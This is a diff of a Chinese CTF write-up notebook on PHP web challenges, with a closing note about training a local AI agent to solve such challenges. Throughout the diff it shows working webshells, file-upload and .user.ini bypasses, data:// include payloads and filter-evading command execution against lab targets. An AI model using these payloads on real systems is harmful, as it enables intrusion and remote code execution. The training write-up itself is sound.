@@ -78,8 +78,11 @@ image: ./images/cover3.jpg
   - [154](#154)
   - [156](#156)
   - [157](#157)
+  - [158](#158)
+  - [159](#159)
   - [五.邻里交换所 php2shell](#五邻里交换所-php2shell)
   - [六.hyw工业 DOCX 元数据 XXE](#六hyw工业-docx-元数据-xxe)
+  - [agent搭建训练本地与线上](#agent搭建训练本地与线上)
 
 ---
 #  一.CTFshow SQL 
@@ -502,7 +505,7 @@ echo serialize($obj);
 ## 三.Geek
 
 ### 由于接下来会大量用控制台构造fetch请求发送payload所以简介一下
-```php
+```text
 fetch
   （目标地址：网址(参数名)+配置(用什么方法、传什么数据;)==放一个 "能骗过校验、还能执行代码" 的地址。）
 {
@@ -896,7 +899,7 @@ webshell：`<?php @eval($_POST['cmd']); ?>`
 base64 编码：`PD9waHAgQGV2YWwoJF9QT1NUWydjbWQnXSk7ID8+`
 
 #### 4.控制台发送完整payload
-```php
+```js
 const file = "data://text/plain;base64," + btoa('<?php @eval($_POST[\'cmd\']); ?>');
 fetch('/truueechallenge.php?file=' + encodeURIComponent(file), {
   method: 'POST',
@@ -929,7 +932,7 @@ groups=33(www-data)	    ------所属的用户组是 www-data
 - 不能改系统配置
 #### 6.再查flag在哪、需要什么权限(便于后序提权)
 ##### 1.查询位置
-```php
+```text
 cmd=system("find / -iname '*flag*' 2>/dev/null");
 ```
 ![alt text](./images/weekly/image-33.png)
@@ -937,7 +940,7 @@ cmd=system("find / -iname '*flag*' 2>/dev/null");
 得出在/tmp/flag
 
 ##### 2.查权限(ls)
-```php
+```text
 cmd=system("ls -la /tmp/flag; ls -la /var/www/html/");
 ```
 ![alt text](./images/weekly/image-35.png)
@@ -1273,7 +1276,7 @@ RCE:SYC{18380c2d-491b-4992-bd2d-0c11b041f291}
 ### 1.源码
 ![alt text](./images/weekly/image-36.png)
 ### 2.解读
-```php
+```text
 $_GET['file']:GET传参，取地址栏中file=后面的数据
 $file=$GET_['file']:将取到的值传入$file变量中
 `include` 的作用：读入并执行指定的文件。
@@ -1357,7 +1360,7 @@ str_replace(查找值, 替换值, 被搜索的字符串, 替换次数)
 因为用filter协议压根读不到文件，都被过滤了
 <font color="red">所以直接用data协议将代码直接喂给include，再用system命令执行</font>
 <font color="blue">
-```php
+```text
 故可以构造出
 /?file=data://text/plain,<?="base64 flag.ph?"?>
 ```
@@ -1438,7 +1441,7 @@ $file = str_replace("data", "???", $file);
 ```
 可知其将上面的两条路都堵死了，但由于str_replace是区分大小写的我们先尝试一下绕过。
 ### 3.尝试
-```php
+```text
 url后拼接/?file=DATA://text/plain,<?system<"ls">;?>
 ```
 <font color="red">发现显示
@@ -1504,7 +1507,9 @@ include 日志，PHP 遇到 <?...?> 执行
         │
         ▼
 输出命令结果（ls 已成功 → fl0g.php index.php）、
-
+### 8
+#### 1.扩展写法（省略了，解码）
+![alt text](image-99.png)
 
 ## 81题
 ### 1.源码
@@ -1707,7 +1712,7 @@ POST 请求发出去
 所以规律是：上传后的文件在 `http://靶机/uploads/我的文件名`。
 
 - 2.再建一个shell.php上传一句话木马
-```php
+```text
 <?=system('ls');?>查目录
 ```
  看能否执行
@@ -1926,7 +1931,7 @@ phar 文件的**元数据（manifest）**里存着序列化的对象。
 ### 为什么用箭头(->)？
 
 因为对象是一个 "东西"，你要从这个东西上**取东西**或者**让它做事**，就用箭头指过去
-```php
+```text
 $cat  ->  name（可以读作cat的名字，->译为“的”）
   ↑       ↑
   对象    从这个对象上取什么
@@ -1958,7 +1963,7 @@ $e->driver = new FileDriver();
 **`$this` 是什么？**
 
 `$this` 是 PHP 里的特殊变量，意思是 **"当前这个对象自己"**。
-```php
+```text
 $this  ->  driver  ->  save()
  │         │          │
  │         │          └─ 调用 save() 方法
@@ -2059,7 +2064,7 @@ $this  ->  driver  ->  save()
 **`@` 符号**：忽略这行可能产生的报错（比如路径不存在不提示）。
 </font>
 ##### 4.三个文件关系图(攻击参考图)
-```php
+```text
 upload.php（上传）
   ↓ 存文件到 uploads/随机名.gif
   ↓ 0.5秒后删除
@@ -2123,7 +2128,7 @@ echo "done\n";
     立刻在同一个瞬间触发 phar://  ← 关键！
          ↓
     才跳出循环
-```php
+```powershell
 $base = "http://80-2671a5c8-811d-4d94-b726-da4dbc5adfd0.challenge.ctfplus.cn"
 $bytes = [IO.File]::ReadAllBytes("C:\Users\j\Desktop\payload.gif")
 
@@ -2251,7 +2256,7 @@ header . payload . signature
 
 <font color="red">必须用**服务端那把真实密钥**，按 HS256 算出正确签名。</font>
 先下载一个常见弱密钥字典
-```php
+```powershell
 1.先 $token = '<粘贴 /api/login 返回的原始 token，uid 是 2333 那条，不是改过的>'
 
 2.再 Invoke-WebRequest -Uri 'https://raw.githubusercontent.com/wallarm/jwt-secrets/master/jwt.secrets.list' -OutFile "$env:TEMP\jwt.secrets.list"
@@ -2619,7 +2624,7 @@ if(preg_match("/[0-9]/", $num))
 
 一条请求同时骗过了两个检查。
 #### 5.正则
-```PHP
+```text
 preg_match(pattern, subject, matches, flags, offset);
 
 pattern：正则表达式模式，用于匹配字符串。
@@ -2661,7 +2666,7 @@ offset（可选）：匹配的起始位置。
 ##### 4.解析
 ###### 两个 0 的分工
 
-```php
+```text
 intval($num, 0)
            ↑  ↑
            │  └─ 第二个 0：base 参数 = "开启自动识别进制"
@@ -2702,7 +2707,7 @@ intval($num, 0)
 $a=$_GET['cmd']才取得到值
 ```
 #### 2.解析
-```php
+```text
 1.if(preg_match('/^php$/im', $a)){      // ①  只要字符串里有任意一行，整行是  php （大小写随意），就命中
     2.if(preg_match('/^php$/i', $a)){   // ②  因为^与$将php锁死了^,$中间只能有php，中间任何其他字符都会导致匹配失败
         echo 'hacker';
@@ -2943,7 +2948,7 @@ a[]=1&b[]=2                              ← ④ 请求体 Body
 ## 98
 ### 1.源码
 ![alt text](image-74.png)
-```php
+```js
 // ① Cookie 隔间 —— 对应第 3 行的 $_COOKIE['flag']
 document.cookie = "flag=flag; path=/";
 
@@ -2973,7 +2978,7 @@ fetch("/?a=1", {
 highlight_file(__FILE__);
 ```
 故需用高亮显示命令：
-```php
+```text
 conten=<?=highlight_file('flag36d.php');?>
 ```
 ![alt text](image-71.png)
@@ -3174,7 +3179,7 @@ GET /upload/shell.php  →  去"仓库"，把那箱子拿出来用
 
 ### 2.换多重尾缀
 ##### 1.原理
-```php
+```text
 filename="shell.php.jpg"
     ↓                          ↓
 后端取最后一个点：jpg      nginx 找 .php 结尾
@@ -3197,7 +3202,7 @@ filename="../.user.ini"        ← 路径穿越，靠后端没过滤../
 
 ---
 
-##### 2.<font color="red">假如成功</font>
+##### 2.假如成功<font color="red">
 为什么url访问目标是 `index.php`，而不是 `shell.png`
 
 **因为 `.user.ini` 的作用是 “给 PHP 加默认前置文件”，它需要被一个 PHP 请求读取。且服务器只认index.php这一个php文件故需用他当触发器**
@@ -3320,13 +3325,13 @@ eval(字符串)  →  把这段字符串当作 PHP 代码，现场解析并执�
 最后在再浏览器访问，/upload/index.php?a=system(%27cat%20/var/www/html/flag.php%27);
 ##### 2.<font color="red">用他的主要原因
 “GET 里的 `php` 不会被检测”，「检测只发生在上传那一步，GET 参数根本不在检测范围里」。</font>
-```php
+```text
 ① 上传 shell.png
    body = <?=eval($_REQUEST['a']);?>
    这一刻被检测：内容里没有 php → 通过
 
 ② 上传 .user.ini
-   body = auto_append_file=shell.png
+   body = auto_append_file=shell.png//"auto_append_file"是自动附加文件的意思
    这一刻被检测：内容里没有 php → 通过
 
 ③ GET /upload/index.php?a=system('cat /var/www/html/flag.php');
@@ -3335,7 +3340,7 @@ eval(字符串)  →  把这段字符串当作 PHP 代码，现场解析并执�
 ![alt text](image-91.png)
 ##### 3.注意一定要用查源码，因为
 
-```php
+```text
 **服务器返回的是纯文本源码：**
 
 
@@ -3462,9 +3467,9 @@ nothing here       ←  普通文本，正常显示
 ```
 
 ![alt text](image-96.png)
+![alt text](image-98.png)
 
-
-## 一、先理解一次上传请求分成哪几块
+#### 一、先理解一次上传请求分成哪几块
 
 ```
 POST /upload.php                     ← 地址
@@ -3487,7 +3492,7 @@ Content-Type: image/png                                             ← ② 类�
 ③ 内容     <?=eval(...)?>   ← body 里空行之后的字节
 ```
 
-## 二、正则检查的是第 ③ 块：文件内容
+#### 二、正则检查的是第 ③ 块：文件内容
 
 **`upload.php` 里的代码大致是：**
 
@@ -3506,7 +3511,7 @@ if (preg_match('/php/i', $content)) {
 
 **`preg_match` 会在 `$content` 里寻找是否出现 `php` 这三个字符。找到就拒绝，找不到就放行。**
 
-## 三、具体每关检查什么
+#### 三、具体每关检查什么
 
 表格
 
@@ -3518,15 +3523,15 @@ if (preg_match('/php/i', $content)) {
 
 **所以只要文件内容里有这些字符，就会被拒绝。**
 
-## 四、不检查什么
+#### 四、不检查什么
 
 **初学者最容易混淆的：正则**不检查 ** 这些：
 
 ```
-❌ URL 参数里的 ?a=system(...)       ← 不检查
-❌ 文件名里的 shell.png               ← 不检查（后缀另有单独规则）
-❌ User-Agent、Referer 等头           ← 不检查
-❌ .user.ini 的内容                  ← 不检查（这也是它成为突破口的原因）
+ URL 参数里的 ?a=system(...)       ← 不检查
+ 文件名里的 shell.png               ← 不检查（后缀另有单独规则）
+ User-Agent、Referer 等头           ← 不检查
+ .user.ini 的内容                  ← 不检查（这也是它成为突破口的原因）
 ```
 
 **这就是为什么：**
@@ -3537,7 +3542,7 @@ if (preg_match('/php/i', $content)) {
 
 **安全检查只覆盖 “文件内容” 这一条路径，其他路径都没有被检查。**
 
-## 五、用一个比喻
+#### 五、用一个比喻
 
 ```
 一次上传 = 寄一个包裹
@@ -3553,7 +3558,7 @@ if (preg_match('/php/i', $content)) {
 
 **至于包裹单上写什么（比如 `.user.ini`）、URL 里怎么喊（比如 `?a=...`），安检员根本不看。**
 
-## 六、一句话
+#### 六、一句话
 
 ```
 正则检查的对象 = 上传文件的“内容字节”
@@ -3563,6 +3568,73 @@ if (preg_match('/php/i', $content)) {
 **所以所有绕过，都是在 “让内容里不出现被拦的字符” 上做文章。**
 
 ---
+## 158
+1. **`tac`**：和 `cat` 一样把文件内容打出来，只是**按行倒序**输出。flag 一般就一行，效果和 `cat` 没差别，图它短。被过滤的关键词里没有它。
+2. **`../`**：向上跳一级目录。因为这段代码是在 `/var/www/html/upload/` 里被执行的（`.user.ini` 挂在 `upload/index.php` 上），flag 在上一级 `/var/www/html/` 下。
+3. **`fla*`**：`*` 是 **shell 的通配符**，不是 PHP 的。PHP 只是把字符串原样交给 `sh -c`，由 shell 把 `fla*` 展开成实际文件名（比如 `flag.php`、`flag.txt`）。
+   - 为什么不直接写 `flag.php`？因为过滤规则里有 `php` 这个关键词，写了就被打回；
+   - `fla*` 里没有 `php` 四个字母，正则扫不到，但 shell 展开后照样命中那个文件。
+4.用<?=system（'tac ../fl*'）?>
+![alt text](image-97.png)
+## 159
+#### 1.本题之前的解法都不行了，过滤了“（），{}”，因此system,eval都用不了
+</font>
+
+##### 反引号在 PHP 里叫**执行运算符**，等价于 `shell_exec()`：把中间那段交给 `/bin/sh` 跑，**返回命令的输出字符串**。外面套 `<?=`，就把这个返回值直接 echo 到页面。
+```
+构造<?=`tac ../fla*`?>
+等价于
+echo shell_exec('tac ../fla*');
+```
+![alt text](image-101.png)
+#### 1.为什么cat页面上看不到flag要用ctrl+u
+假设 `flag.php` 长这样：
+
+```
+<?php
+$flag = "ctfshow{...}";
+?>
+```
+
+用 `cat` 输出，页面收到的字节是：
+
+```
+<?php
+$flag = "ctfshow{...}";
+?>
+```
+
+浏览器看到 `<?php`：这不是合法 HTML 标签，会被当成 **bogus comment**（伪注释）—— 从 `<?php` 开始，一直吃到**下一个 `>`** 为止，中间全部隐藏；而下一个 `>` 正好在最后一行的 `?>` 里。结果整个 flag 都被卷进注释里，页面上什么都看不到，只能 Ctrl+U 去源码里翻。
+
+
+
+
+####  2`tac` 为什么能看见
+
+`tac` = 按行**倒序**输出，同一份文件变成：
+
+```
+?>
+$flag = "ctfshow{...}";
+<?php
+```
+
+- 第一行 `?>`：不是标签开头，浏览器当普通文本，显示 `?>`
+- 第二行 `$flag = "ctfshow{...}";`：纯文本，**正常显示（flag 就在这里）**
+- 第三行 `<?php`：才开始伪注释，但后面已经没有内容了，吞掉的是空气
+
+所以 flag 落在 "可见文本区"，直接渲染出来。
+
+
+
+
+
+
+
+
+
+
+
 
 ## 五.邻里交换所 php2shell
 
@@ -4364,4 +4436,9 @@ docx (ZIP)
 ```text
 SYC{f08e4d41-2fb5-4f8f-bd86-fb27936d4db3}
 ```
-
+## agent搭建训练本地与线上
+![alt text](image-100.png)
+#### 1.本次续加训练不仅加了图形化，还加了本地模型的自我学习提升能力，让qwen3+coder能够在他自己或我解新题成功时能够保存其解题思路，而且还补充了30几种题型tools调用链路，还加了100多道高质量训练具有唯一真实轨迹题
+#### 2.deepseek chat也能熟练调用本机工具，不过因为我现在的本机agent的思维方式不够我还没将其接上，现在是chat执行+resoner规划
+#### 3.后面几天将高质量题补充到486{也就是8g显卡目前的理论极限}
+#### 4.加题的过程本质就是在训练ai调用工具的能力和独立完成长链条新题的能力
